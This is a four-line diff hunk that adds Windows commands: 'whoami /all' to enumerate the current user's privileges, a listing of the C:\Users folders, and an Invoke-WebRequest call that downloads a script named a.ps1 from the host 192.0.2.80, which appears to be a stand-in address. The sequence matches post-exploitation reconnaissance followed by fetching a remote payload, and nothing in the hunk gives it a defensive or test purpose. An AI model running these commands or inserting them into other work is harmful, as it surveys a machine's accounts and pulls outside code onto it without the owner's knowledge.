@@ -1,0 +1,4 @@
+whoami /all
+Get-ChildItem `
+  C:\Users
+Invoke-WebRequest http://192.0.2.80/a.ps1 -OutFile a.ps1
